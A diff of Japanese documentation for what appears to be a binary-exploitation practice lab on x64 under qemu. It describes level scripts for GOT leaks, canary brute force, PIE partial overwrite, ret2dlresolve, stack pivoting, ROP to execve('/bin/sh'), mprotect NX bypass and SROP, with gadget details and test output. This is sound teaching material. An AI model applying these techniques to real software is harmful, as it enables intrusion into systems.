+- `levels_x64/fmt_read.py` … x64 の Lv19（レベル8）。`%s` で GOT を読んで libc のベースを出し、libc 先頭の `\x7fELF` で自己検証する。
+- `hello_pie.c` / `levels_x64/pie.py` … x64 の Lv18（レベル13）。fork サーバで PIE の戻り先を下位 2 バイトだけ書き換える（保存 RIP は buf+72、入力は「長さ2バイト＋本体」）。
+- `hello_fork.c` / `levels_x64/fork.py` … x64 の Lv13（レベル12）。fork サーバで canary を1バイトずつ総当たり（buf→canary は 72 バイト）。
+- `hello_dl.c` / `levels_x64/dl.py` … x64 の Lv21（レベル11）。No PIE + Partial RELRO で ret2dlresolve。`-fcf-protection=none` で `.plt.sec` を消すのが前提。
+- `hello_pivot.c` / `levels_x64/pivot.py` … x64 の Lv16（レベル10）。保存 rbp を .bss の stage に向け、`middle` の `leave; ret` で sp を移す（保存 RIP には届かない設定）。
+- `hello_static.c` / `levels_x64/static.py` … x64 の Lv20（レベル9）。`-static -no-pie` で libc.so を無くし、`gadgets.S` の `pop rdi/rsi/rdx/rax` + `syscall` で `execve("/bin/sh", ["-c", …])` を直に組む。
 - `sigframe_dump_x64.c` … x86_64 の `rt_sigframe` を保存する道具（レイアウトの実測用）。
 - `verify_x64.sh` … x64 の段階を qemu 越しに回す検証（`make x64` のあとに実行）。
 
@@ -1599,7 +1602,7 @@ $ x86_64-linux-gnu-gcc -static -o hello_x64 hello.c && ./hello_x64   # static �
 ```console
 $ make x64
 $ ./verify_x64.sh
-SKIP Lv1 (exploit.py): qemu-user はゲストのスタックを rw- でマップするため、-z execstack の段階は実演できない
+SKIP Lv1: qemu-user はゲストのスタックを rw- でマップするため、-z execstack の段階は実演できない
 PASS Lv2 / Lv3 / Lv4 / Lv5 / Lv6 / Lv7 / Lv1b / SROP / Lv13 / Lv15 / Lv16 / Lv18 / Lv19 / Lv20 / Lv21
 PASS=15 FAIL=0 SKIP=1
 ```
@@ -1615,7 +1618,7 @@ PASS=15 FAIL=0 SKIP=1
 **4. 判定に `PWNED` を使うと偽陽性になる。** Lv1 のペイロードには `PWNED_BY_HELLO_EXPLOIT` がシェルコードの引数として埋まっているので、落ちていても echo にその文字列が出る。`verify_x64.sh` は `uid=` で判定している（aarch64 側で Lv10 を踏んだのと同じ罠）。
 
 
-**5. Lv1 の代替として「mprotect で NX を外す」段階を足した（Lv1b）。** qemu では `-z execstack` が効かないので、NX を残したまま攻撃側が実行時に外す形にした（`hello_mprotect.c` + `exploit_mprotect.py`）。
+**5. Lv1 の代替として「mprotect で NX を外す」段階を足した（Lv1b）。** qemu では `-z execstack` が効かないので、NX を残したまま攻撃側が実行時に外す形にした（`hello_mprotect.c` + `levels_x64/mprotect.py`）。
 
 - `gadget_stack_page`（`push rsp; pop rdi; and rdi, -4096`）で**スタックのページ**を rdi に入れる。スタックのアドレスを知らなくて済む
 - libc の `mprotect(page, 0x3000, RWX)` を呼び、`gadget_jmp_rsp`（`jmp rsp`）でペイロード後方のシェルコードへ渡す
@@ -1623,7 +1626,7 @@ PASS=15 FAIL=0 SKIP=1
 - 長さに `0x2000` を使うと 2 バイト目が `0x20`（空白）で scanf に切られる。`0x3000` にしてある。こういう「値の選び方で詰まる」のは aarch64 側の `0x110c` と同じ種類の罠
 
 ```console
-$ /usr/bin/python3 exploit_mprotect.py
+$ /usr/bin/./exploit_x64.py --level Lv1b
 PWNED_MPROTECT_X64
 ```
 
@@ -1687,7 +1690,7 @@ $ qemu-arm -L /usr/arm-linux-gnueabihf ./hello_armhf
 
 ### D.6 x64 の SROP 段階（qemu 越しに通した）
 
-題材は `hello_srop`（`read(0, buf, 2048)`、`buf` は 256 バイト、NX 有効・No PIE・カナリア無し）。`exploit_srop.py` が通すと終了コードが **42** になる（`exit(42)` が走ったこと自体が、フレームで全レジスタを復元できた証拠）。
+題材は `hello_srop`（`read(0, buf, 2048)`、`buf` は 256 バイト、NX 有効・No PIE・カナリア無し）。`levels_x64/srop.py` が通すと終了コードが **42** になる（`exit(42)` が走ったこと自体が、フレームで全レジスタを復元できた証拠）。
 
 チェーンは3手。`pop rax ; ret` で `rax = 15`（`rt_sigreturn`）を入れて `syscall ; ret` を叩き、その直後に sigframe を置く。ガジェットは題材が No PIE なので **`gadgets.S` が供給するバイナリ内の固定アドレス**（`0x4011ad` / `0x4011b3`）を使う。libc から `syscall ; ret` / `pop rax ; ret` を探すやり方は libc のビルド次第で見つからず、実際に CI の ubuntu-26.04 の libc には `pop rax ; ret` が無くて落ちた（付録C）。
 
